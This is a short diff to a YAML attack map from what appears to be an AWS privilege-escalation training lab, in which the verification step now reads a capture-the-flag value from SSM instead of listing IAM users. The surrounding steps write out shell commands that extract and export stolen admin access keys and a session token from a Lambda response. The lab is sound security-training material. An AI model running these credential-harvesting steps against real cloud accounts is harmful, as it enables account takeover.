@@ -101,7 +101,7 @@ attackMap:
         - description: "Parse and export the extracted admin credentials"
           command: "BODY=$(cat /tmp/response.json | jq -r '.body') && export AWS_ACCESS_KEY_ID=$(echo \"$BODY\" | jq -r '.AWS_ACCESS_KEY_ID') && export AWS_SECRET_ACCESS_KEY=$(echo \"$BODY\" | jq -r '.AWS_SECRET_ACCESS_KEY') && export AWS_SESSION_TOKEN=$(echo \"$BODY\" | jq -r '.AWS_SESSION_TOKEN')"
         - description: "Verify administrator access"
-          command: "aws sts get-caller-identity && aws iam list-users --max-items 3 --output table"
+          command: "aws sts get-caller-identity && aws ssm get-parameter --name /pathfinding-labs/flags/lambda-001-to-admin --query 'Parameter.Value' --output text"
 
     - from: target-role
       to: ctf-flag
